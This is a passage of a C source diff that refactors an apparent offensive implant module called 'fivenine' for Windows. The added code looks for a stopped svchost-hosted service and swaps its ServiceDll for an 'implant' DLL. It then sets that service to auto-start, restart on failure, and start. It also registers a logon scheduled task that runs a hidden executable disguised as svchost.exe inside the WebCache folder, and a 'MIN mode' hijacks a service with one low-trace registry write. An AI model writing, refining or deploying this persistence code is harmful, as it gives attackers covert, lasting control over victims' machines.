-                        strncpy(name_out, name, name_len - 1);
-                        name_out[name_len - 1] = '\0';
-                        *start_out = cfg->dwStartType;
-                        found = 0;
-                    }
-                }
-            }
-            free(cfg);
         }
-        CloseServiceHandle(svc);
-        if (found == 0) break;
+        if (fvn_is_blocked(name)) {
+            continue;
+        }
+        if (fvn_candidate_from_service(scm, name, require_auto, implant_dll, candidate)) {
+            found = true;
+            break;
+        }
     }
-    free(svcs);
+
+    free(services);
     return found;
 }
 
-static int svc_set_failure_restart(SC_HANDLE svc, int enable) {
-    SERVICE_FAILURE_ACTIONSA sfa;
-    SC_ACTION act;
-    ZeroMemory(&sfa, sizeof(sfa));
-    ZeroMemory(&act, sizeof(act));
+static bool fvn_set_start_type(SC_HANDLE service, DWORD start_type) {
+    if (service == NULL) {
+        return false;
+    }
+
+    return ChangeServiceConfigA(service, SERVICE_NO_CHANGE, start_type, SERVICE_NO_CHANGE, NULL,
+                                NULL, NULL, NULL, NULL, NULL, NULL) != 0;
+}
+
+static bool fvn_set_failure_restart(SC_HANDLE service, bool enable) {
+    if (service == NULL) {
+        return false;
+    }
+
+    SERVICE_FAILURE_ACTIONSA actions = {0};
+    SC_ACTION action = {0};
+    actions.cActions = 1U;
+    actions.lpsaActions = &action;
 
     if (enable) {
-        act.Type = SC_ACTION_RESTART;
-        act.Delay = 5000; /* relance automatique 5 s après un arrêt brutal */
-        sfa.dwResetPeriod = 86400;
-        sfa.cActions = 1;
-        sfa.lpsaActions = &act;
+        action.Type = SC_ACTION_RESTART;
+        action.Delay = (DWORD)FVN_FAILURE_DELAY_MS;
+        actions.dwResetPeriod = (DWORD)FVN_FAILURE_RESET_PERIOD;
     } else {
-        act.Type = SC_ACTION_NONE;
-        sfa.cActions = 1;
-        sfa.lpsaActions = &act;
+        action.Type = SC_ACTION_NONE;
     }
-    return ChangeServiceConfig2A(svc, SERVICE_CONFIG_FAILURE_ACTIONS, &sfa)
-               ? 0 : -1;
+
+    return ChangeServiceConfig2A(service, SERVICE_CONFIG_FAILURE_ACTIONS, &actions) != 0;
 }
 
-int fivenine_svc_install(const char *dll_path, char *info_out, size_t info_len) {
-    if (!dll_path || !dll_path[0]) return -1;
-    if (!IsUserAnAdmin()) {
-        snprintf(info_out, info_len, "prerequis: droits administrateur requis");
-        return FSVC_ERR_NOT_ADMIN;
+static bool fvn_wait_state(SC_HANDLE service, DWORD desired, int attempts) {
+    if (service == NULL || attempts <= 0) {
+        return false;
     }
 
-    SC_HANDLE scm = OpenSCManagerA(NULL, NULL, SC_MANAGER_ENUMERATE_SERVICE);
-    if (!scm) {
-        snprintf(info_out, info_len, "OpenSCManager a echoue (err=%lu)",
-                 GetLastError());
-        return FSVC_ERR_NO_SCM;
-    }
-
-    char svc_name[256] = {0};
-    char orig_dll[MAX_PATH] = {0};
-    DWORD orig_dll_type = REG_EXPAND_SZ;
-    DWORD orig_start = SERVICE_DEMAND_START;
-
-    if (svc_find_candidate(scm, svc_name, sizeof(svc_name), orig_dll,
-                           sizeof(orig_dll), &orig_dll_type, &orig_start) != 0) {
-        CloseServiceHandle(scm);
-        snprintf(info_out, info_len,
-                 "aucun service svchost eligible (arrete + ServiceDll) trouve");
-        return FSVC_ERR_NO_CANDIDAT;
-    }
-
-    if (svc_save_backup(svc_name, orig_start, orig_dll, orig_dll_type) != 0) {
-        CloseServiceHandle(scm);
-        snprintf(info_out, info_len, "sauvegarde registre impossible (err=%lu)",
-                 GetLastError());
-        return FSVC_ERR_BACKUP;
-    }
-
-    if (svc_write_servicedll(svc_name, dll_path) != 0) {
-        svc_delete_backup();
-        CloseServiceHandle(scm);
-        snprintf(info_out, info_len,
-                 "remplacement ServiceDll impossible (err=%lu)", GetLastError());
-        return FSVC_ERR_MODIFY;
-    }
-
-    SC_HANDLE svc = OpenServiceA(scm, svc_name,
-                                 SERVICE_CHANGE_CONFIG | SERVICE_START |
-                                 SERVICE_QUERY_STATUS);
-    if (!svc) {
-        svc_delete_backup();
-        CloseServiceHandle(scm);
-        snprintf(info_out, info_len, "OpenService a echoue (err=%lu)",
-                 GetLastError());
-        return FSVC_ERR_MODIFY;
-    }
-
-    /* Démarrage automatique au boot + reprise sur arrêt brutal. */
-    ChangeServiceConfigA(svc, SERVICE_NO_CHANGE, SERVICE_AUTO_START,
-                         SERVICE_NO_CHANGE, NULL, NULL, NULL, NULL, NULL,
-                         NULL, NULL);
-    svc_set_failure_restart(svc, 1);
-
-    int rc = FSVC_ERR_START;
-    if (StartServiceA(svc, 0, NULL) || GetLastError() == ERROR_SERVICE_ALREADY_RUNNING) {
-        /* Attend que le service passe RUNNING (max 15 s). */
-        SERVICE_STATUS ss = {0};
-        for (int i = 0; i < 30; i++) {
-            if (QueryServiceStatus(svc, &ss) &&
-                ss.dwCurrentState == SERVICE_RUNNING) {
-                rc = 0;
-                break;
-            }
-            if (ss.dwCurrentState == SERVICE_STOPPED) break;
-            Sleep(500);
+    for (int attempt = 0; attempt < attempts; attempt++) {
+        SERVICE_STATUS status = {0};
+        if (QueryServiceStatus(service, &status) && status.dwCurrentState == desired) {
+            return true;
         }
+        if (status.dwCurrentState == SERVICE_STOPPED && desired != SERVICE_STOPPED) {
+            return false;
+        }
+        Sleep((DWORD)FVN_WAIT_MS);
     }
-    CloseServiceHandle(svc);
-    CloseServiceHandle(scm);
 
-    if (rc == 0)
-        snprintf(info_out, info_len,
-                 "svc=%s hijacke: ServiceDll->implant, demarrage auto, "
-                 "reprise sur echec activee", svc_name);
-    else
-        snprintf(info_out, info_len,
-                 "svc=%s hijacke mais echec au demarrage (err=%lu)",
-                 svc_name, GetLastError());
-    return rc;
+    return false;
 }
 
-int fivenine_svc_uninstall(char *info_out, size_t info_len) {
-    char svc_name[256] = {0};
-    char orig_dll[MAX_PATH] = {0};
-    DWORD orig_dll_type = REG_EXPAND_SZ;
-    DWORD orig_start = SERVICE_DEMAND_START;
-
-    if (!IsUserAnAdmin()) {
-        snprintf(info_out, info_len, "prerequis: droits administrateur requis");
-        return FSVC_ERR_NOT_ADMIN;
+static bool fvn_start_service(SC_HANDLE service) {
+    if (service == NULL) {
+        return false;
     }
 
-    if (svc_load_backup(svc_name, sizeof(svc_name), &orig_start, orig_dll,
-                        sizeof(orig_dll), &orig_dll_type) != 0) {
-        snprintf(info_out, info_len, "aucune sauvegarde de service trouvee");
-        return -1;
+    if (StartServiceA(service, 0, NULL)) {
+        return fvn_wait_state(service, SERVICE_RUNNING, FVN_WAIT_START_ATTEMPTS);
     }
 
-    SC_HANDLE scm = OpenSCManagerA(NULL, NULL, SC_MANAGER_CONNECT);
-    if (!scm) {
-        snprintf(info_out, info_len, "OpenSCManager a echoue (err=%lu)",
-                 GetLastError());
-        return FSVC_ERR_NO_SCM;
+    if (GetLastError() == ERROR_SERVICE_ALREADY_RUNNING) {
+        return fvn_wait_state(service, SERVICE_RUNNING, FVN_WAIT_START_ATTEMPTS);
     }
 
-    SC_HANDLE svc = OpenServiceA(scm, svc_name,
-                                 SERVICE_STOP | SERVICE_QUERY_STATUS |
-                                 SERVICE_CHANGE_CONFIG);
-    if (svc) {
-        SERVICE_STATUS ss;
-        ControlService(svc, SERVICE_CONTROL_STOP, &ss);
-        for (int i = 0; i < 20; i++) { /* max 10 s */
-            if (QueryServiceStatus(svc, &ss) &&
-                ss.dwCurrentState == SERVICE_STOPPED)
-                break;
-            Sleep(500);
+    return false;
+}
+
+static bool fvn_stop_service(SC_HANDLE service) {
+    if (service == NULL) {
+        return false;
+    }
+
+    SERVICE_STATUS status = {0};
+    if (!ControlService(service, (DWORD)SERVICE_CONTROL_STOP, &status)) {
+        return false;
+    }
+
+    return fvn_wait_state(service, SERVICE_STOPPED, FVN_WAIT_STOP_ATTEMPTS);
+}
+
+/* Full mode: save state, hijack ServiceDll, set auto-start/restart, start. */
+static fivenine_status_e fvn_apply_full_hijack(SC_HANDLE scm, const fvn_candidate_s *candidate,
+                                               const char *dll_path) {
+    if (scm == NULL || candidate == NULL || dll_path == NULL) {
+        return FIVENINE_ERR_PARAM;
+    }
+
+    if (!fvn_backup_save(candidate)) {
+        return FIVENINE_ERR_BACKUP;
+    }
+
+    if (!fvn_service_write_dll(candidate->name, dll_path)) {
+        (void)fvn_backup_delete();
+        return FIVENINE_ERR_MODIFY;
+    }
+
+    SC_HANDLE service = OpenServiceA(scm, candidate->name,
+                                     SERVICE_CHANGE_CONFIG | SERVICE_START | SERVICE_QUERY_STATUS);
+    if (service == NULL) {
+        (void)fvn_backup_delete();
+        return FIVENINE_ERR_MODIFY;
+    }
+
+    fivenine_status_e status = FIVENINE_OK;
+    if (!fvn_set_start_type(service, (DWORD)SERVICE_AUTO_START) ||
+        !fvn_set_failure_restart(service, true) || !fvn_start_service(service)) {
+        status = FIVENINE_ERR_START;
+    }
+
+    CloseServiceHandle(service);
+    return status;
+}
+
+/*
+ * Restore before stopping: the service may host this payload thread, which
+ * must already have written the restored registry state.
+ */
+static fivenine_status_e fvn_restore_full(SC_HANDLE service, const char *service_name,
+                                          const char *original_dll, DWORD original_type,
+                                          DWORD original_start) {
+    if (service == NULL || service_name == NULL || original_dll == NULL) {
+        return FIVENINE_ERR_PARAM;
+    }
+
+    if (!fvn_set_start_type(service, original_start)) {
+        return FIVENINE_ERR_MODIFY;
+    }
+
+    (void)fvn_set_failure_restart(service, false);
+
+    if (!fvn_service_write_dll_typed(service_name, original_dll, original_type)) {
+        return FIVENINE_ERR_MODIFY;
+    }
+    if (!fvn_backup_delete()) {
+        return FIVENINE_ERR_MODIFY;
+    }
+
+    (void)fvn_stop_service(service);
+    return FIVENINE_OK;
+}
+
+static bool fvn_run_process(char *command, bool wait, DWORD *exit_code) {
+    if (command == NULL) {
+        return false;
+    }
+
+    STARTUPINFOA startup = {0};
+    startup.cb = sizeof(startup);
+    startup.dwFlags = STARTF_USESHOWWINDOW;
+    startup.wShowWindow = SW_HIDE;
+
+    PROCESS_INFORMATION process = {0};
+    if (!CreateProcessA(NULL, command, NULL, NULL, FALSE, CREATE_NO_WINDOW, NULL, NULL, &startup,
+                        &process)) {
+        return false;
+    }
+
+    if (wait) {
+        (void)WaitForSingleObject(process.hProcess, (DWORD)FVN_SCHTASKS_TIMEOUT_MS);
+    }
+
+    bool ok = true;
+    if (exit_code != NULL) {
+        ok = GetExitCodeProcess(process.hProcess, exit_code) != 0;
+    }
+
+    CloseHandle(process.hThread);
+    CloseHandle(process.hProcess);
+    return ok;
+}
+
+void fivenine_ctx_init(fivenine_ctx_s *ctx) {
+    if (ctx == NULL) {
+        return;
+    }
+
+    memset(ctx, 0, sizeof(*ctx));
+    ctx->original_dll_type = (uint32_t)REG_EXPAND_SZ;
+}
+
+bool fivenine_has_elevated_rights(void) {
+    if (IsUserAnAdmin()) {
+        return true;
+    }
+
+    HANDLE token = NULL;
+    if (!OpenProcessToken(GetCurrentProcess(), TOKEN_QUERY, &token)) {
+        return false;
+    }
+
+    TOKEN_ELEVATION elevation = {0};
+    DWORD length = 0;
+    const BOOL ok =
+        GetTokenInformation(token, TokenElevation, &elevation, sizeof(elevation), &length);
+    CloseHandle(token);
+    return ok != 0 && elevation.TokenIsElevated != 0;
+}
+
+fivenine_status_e fivenine_install(void) {
+    char local_appdata[MAX_PATH] = {0};
+    if (GetEnvironmentVariableA("LOCALAPPDATA", local_appdata, (DWORD)sizeof(local_appdata)) ==
+        0U) {
+        return FIVENINE_ERR_IO;
+    }
+
+    char hidden_exe[FIVENINE_DLL_PATH_MAX + 64] = {0};
+    const int exe_written =
+        snprintf(hidden_exe, sizeof(hidden_exe), "%s\\Microsoft\\Windows\\WebCache\\svchost.exe",
+                 local_appdata);
+    if (exe_written < 0 || (size_t)exe_written >= sizeof(hidden_exe)) {
+        return FIVENINE_ERR_PARAM;
+    }
+
+    char command[FVN_CMD_MAX] = {0};
+    const int command_written =
+        snprintf(command, sizeof(command),
+                 "cmd.exe /c schtasks /create /tn \"%s\" /tr \"\\\"%s\\\"\" "
+                 "/sc onlogon /f",
+                 FVN_TASK_NAME, hidden_exe);
+    if (command_written < 0 || (size_t)command_written >= sizeof(command)) {
+        return FIVENINE_ERR_PARAM;
+    }
+
+    DWORD exit_code = 1U;
+    if (!fvn_run_process(command, true, &exit_code)) {
+        return FIVENINE_ERR_IO;
+    }
+
+    return exit_code == 0U ? FIVENINE_OK : FIVENINE_ERR_MODIFY;
+}
+
+fivenine_status_e fivenine_uninstall(void) {
+    char command[FVN_CMD_MAX] = {0};
+    const int written = snprintf(command, sizeof(command),
+                                 "cmd.exe /c schtasks /delete /tn \"%s\" /f", FVN_TASK_NAME);
+    if (written < 0 || (size_t)written >= sizeof(command)) {
+        return FIVENINE_ERR_PARAM;
+    }
+
+    DWORD exit_code = 1U;
+    if (!fvn_run_process(command, true, &exit_code)) {
+        return FIVENINE_ERR_IO;
+    }
+
+    return exit_code == 0U ? FIVENINE_OK : FIVENINE_ERR_MODIFY;
+}
+
+bool fivenine_is_installed(void) {
+    char command[FVN_CMD_MAX] = {0};
+    const int written = snprintf(command, sizeof(command),
+                                 "cmd.exe /c schtasks /query /tn \"%s\" > nul 2>&1", FVN_TASK_NAME);
+    if (written < 0 || (size_t)written >= sizeof(command)) {
+        return false;
+    }
+
+    DWORD exit_code = 1U;
+    if (!fvn_run_process(command, true, &exit_code)) {
+        return false;
+    }
+
+    return exit_code == 0U;
+}
+
+static bool fvn_open_scm(DWORD access, SC_HANDLE *scm_out, char *info_out, size_t info_len) {
+    if (scm_out == NULL) {
+        return false;
+    }
+
+    SC_HANDLE scm = OpenSCManagerA(NULL, NULL, access);
+    if (scm == NULL) {
+        if (info_out != NULL && info_len > 0U) {
+            (void)snprintf(info_out, info_len, "OpenSCManager failed (err=%lu)", GetLastError());
         }
-        /* Restauration de l'état d'origine. */
-        ChangeServiceConfigA(svc, SERVICE_NO_CHANGE, orig_start,
-                             SERVICE_NO_CHANGE, NULL, NULL, NULL, NULL, NULL,
-                             NULL, NULL);
-        svc_set_failure_restart(svc, 0);
-        CloseServiceHandle(svc);
+        return false;
     }
+
+    *scm_out = scm;
+    return true;
+}
+
+static SC_HANDLE fvn_open_restore_service(SC_HANDLE scm, const char *service_name, char *info_out,
+                                          size_t info_len) {
+    if (scm == NULL || service_name == NULL) {
+        return NULL;
+    }
+
+    SC_HANDLE service = OpenServiceA(scm, service_name,
+                                     SERVICE_STOP | SERVICE_QUERY_STATUS | SERVICE_CHANGE_CONFIG);
+    if (service == NULL && info_out != NULL && info_len > 0U) {
+        (void)snprintf(info_out, info_len,
+                       "svc=%s OpenService failed (err=%lu), backup "
+                       "preserved",
+                       service_name, GetLastError());
+    }
+
+    return service;
+}
+
+static bool fvn_store_min_state(fivenine_ctx_s *ctx, const fvn_candidate_s *candidate) {
+    if (ctx == NULL || candidate == NULL) {
+        return false;
+    }
+
+    if (!fvn_copy_string(ctx->service_name, sizeof(ctx->service_name), candidate->name) ||
+        !fvn_copy_string(ctx->original_dll, sizeof(ctx->original_dll), candidate->dll)) {
+        return false;
+    }
+
+    ctx->original_dll_type = (uint32_t)candidate->dll_type;
+    return true;
+}
+
+static void fvn_report_restore(char *info_out, size_t info_len, const char *service_name,
+                               fivenine_status_e status) {
+    if (info_out == NULL || info_len == 0U || service_name == NULL) {
+        return;
+    }
+
+    if (status == FIVENINE_OK) {
+        (void)snprintf(info_out, info_len, "svc=%s restored (ServiceDll + original start type)",
+                       service_name);
+    } else {
+        (void)snprintf(info_out, info_len, "svc=%s restore failed (backup preserved)",
+                       service_name);
+    }
+}
+
+fivenine_status_e fivenine_svc_install(const char *dll_path, char *info_out, size_t info_len) {
+    if (dll_path == NULL || dll_path[0] == '\0') {
+        fvn_set_message(info_out, info_len, "invalid DLL path");
+        return FIVENINE_ERR_PARAM;
+    }
+    if (!fivenine_has_elevated_rights()) {
+        fvn_set_message(info_out, info_len, "admin rights required");
+        return FIVENINE_ERR_NOT_ADMIN;
+    }
+
+    SC_HANDLE scm = NULL;
+    if (!fvn_open_scm((DWORD)SC_MANAGER_ENUMERATE_SERVICE, &scm, info_out, info_len)) {
+        return FIVENINE_ERR_NO_SCM;
+    }
+
+    fvn_candidate_s candidate = {0};
+    if (!fvn_find_candidate(scm, false, dll_path, &candidate)) {
+        CloseServiceHandle(scm);
+        fvn_set_message(info_out, info_len,
+                        "no eligible svchost service found (stopped + "
+                        "ServiceDll)");
+        return FIVENINE_ERR_NO_CANDIDAT;
+    }
+
+    const fivenine_status_e status = fvn_apply_full_hijack(scm, &candidate, dll_path);
     CloseServiceHandle(scm);
 
-    svc_write_servicedll(svc_name, orig_dll);
-    svc_delete_backup();
+    if (info_out != NULL && info_len > 0U) {
+        if (status == FIVENINE_OK) {
+            (void)snprintf(info_out, info_len,
+                           "svc=%s hijacked: ServiceDll->implant, auto-start, "
+                           "restart-on-failure enabled",
+                           candidate.name);
+        } else {
+            (void)snprintf(info_out, info_len, "svc=%s hijacked but start failed (err=%lu)",
+                           candidate.name, GetLastError());
+        }
+    }
 
-    snprintf(info_out, info_len,
-             "svc=%s restaure (ServiceDll + demarrage d'origine)", svc_name);
-    return 0;
+    return status;
+}
+
+fivenine_status_e fivenine_svc_uninstall(char *info_out, size_t info_len) {
+    if (!fivenine_has_elevated_rights()) {
+        fvn_set_message(info_out, info_len, "admin rights required");
+        return FIVENINE_ERR_NOT_ADMIN;
+    }
+
+    char service_name[FIVENINE_NAME_MAX] = {0};
+    char original_dll[FIVENINE_DLL_PATH_MAX] = {0};
+    DWORD original_type = REG_EXPAND_SZ;
+    DWORD original_start = SERVICE_DEMAND_START;
+
+    if (!fvn_backup_load(service_name, sizeof(service_name), original_dll, sizeof(original_dll),
+                         &original_start, &original_type)) {
+        fvn_set_message(info_out, info_len, "no service backup found");
+        return FIVENINE_ERR_NO_STATE;
+    }
+
+    SC_HANDLE scm = NULL;
+    if (!fvn_open_scm((DWORD)SC_MANAGER_CONNECT, &scm, info_out, info_len)) {
+        return FIVENINE_ERR_NO_SCM;
+    }
+
+    SC_HANDLE service = fvn_open_restore_service(scm, service_name, info_out, info_len);
+    if (service == NULL) {
+        CloseServiceHandle(scm);
+        return FIVENINE_ERR_MODIFY;
+    }
+
+    const fivenine_status_e status =
+        fvn_restore_full(service, service_name, original_dll, original_type, original_start);
+    CloseServiceHandle(service);
+    CloseServiceHandle(scm);
+
+    fvn_report_restore(info_out, info_len, service_name, status);
+    return status;
+}
+
+/* MIN mode: one ServiceDll write; original state stays in session memory. */
+fivenine_status_e fivenine_min_svc_install(fivenine_ctx_s *ctx, const char *dll_path,
+                                           char *info_out, size_t info_len) {
+    if (ctx == NULL || dll_path == NULL || dll_path[0] == '\0') {
+        fvn_set_message(info_out, info_len, "invalid parameter");
+        return FIVENINE_ERR_PARAM;
+    }
+    if (!fivenine_has_elevated_rights()) {
+        fvn_set_message(info_out, info_len, "admin/SYSTEM required (no runas)");
+        return FIVENINE_ERR_NOT_ADMIN;
+    }
+    if (ctx->service_name[0] != '\0') {
+        if (info_out != NULL && info_len > 0U) {
+            (void)snprintf(info_out, info_len,
+                           "already installed in this session (svc=%s), run "
+                           "the MIN uninstall command first",
+                           ctx->service_name);
+        }
+        return FIVENINE_OK;
+    }
+
+    SC_HANDLE scm = NULL;
+    if (!fvn_open_scm((DWORD)SC_MANAGER_ENUMERATE_SERVICE, &scm, info_out, info_len)) {
+        return FIVENINE_ERR_NO_SCM;
+    }
+
+    fvn_candidate_s candidate = {0};
+    if (!fvn_find_candidate(scm, true, dll_path, &candidate)) {
+        CloseServiceHandle(scm);
+        fvn_set_message(info_out, info_len,
+                        "no eligible svchost service found (stopped + "
+                        "AUTO_START + ServiceDll)");
+        return FIVENINE_ERR_NO_CANDIDAT;
+    }
+
+    if (!fvn_service_write_dll_typed(candidate.name, dll_path, REG_EXPAND_SZ)) {
+        CloseServiceHandle(scm);
+        if (info_out != NULL && info_len > 0U) {
+            (void)snprintf(info_out, info_len, "ServiceDll replacement failed (err=%lu)",
+                           GetLastError());
+        }
+        return FIVENINE_ERR_MODIFY;
+    }
+
+    if (!fvn_store_min_state(ctx, &candidate)) {
+        CloseServiceHandle(scm);
+        fvn_set_message(info_out, info_len, "session state too long");
+        return FIVENINE_ERR_PARAM;
+    }
+
+    CloseServiceHandle(scm);
+    if (info_out != NULL && info_len > 0U) {
+        (void)snprintf(info_out, info_len,
+                       "svc=%s ServiceDll->implant (one write, already "
+                       "AUTO_START, no runas/schtasks/backup/restart)",
+                       candidate.name);
+    }
+    return FIVENINE_OK;
+}
+
+fivenine_status_e fivenine_min_svc_uninstall(fivenine_ctx_s *ctx, char *info_out, size_t info_len) {
+    if (ctx == NULL) {
+        fvn_set_message(info_out, info_len, "invalid parameter");
+        return FIVENINE_ERR_PARAM;
+    }
+    if (!fivenine_has_elevated_rights()) {
+        fvn_set_message(info_out, info_len, "admin/SYSTEM required (no runas)");
+        return FIVENINE_ERR_NOT_ADMIN;
+    }
+    if (ctx->service_name[0] == '\0' || ctx->original_dll[0] == '\0') {
+        fvn_set_message(info_out, info_len,
+                        "no original state in memory (different session?) -> "
+                        "restore from snapshot manually");
+        return FIVENINE_ERR_NO_STATE;
+    }
+
+    if (!fvn_service_write_dll_typed(ctx->service_name, ctx->original_dll,
+                                     (DWORD)ctx->original_dll_type)) {
+        if (info_out != NULL && info_len > 0U) {
+            (void)snprintf(info_out, info_len, "svc=%s ServiceDll restore failed",
+                           ctx->service_name);
+        }
+        return FIVENINE_ERR_MODIFY;
+    }
+
+    if (info_out != NULL && info_len > 0U) {
+        (void)snprintf(info_out, info_len, "svc=%s ServiceDll restored (ok)", ctx->service_name);
+    }
+    fivenine_ctx_init(ctx);
+    return FIVENINE_OK;
 }
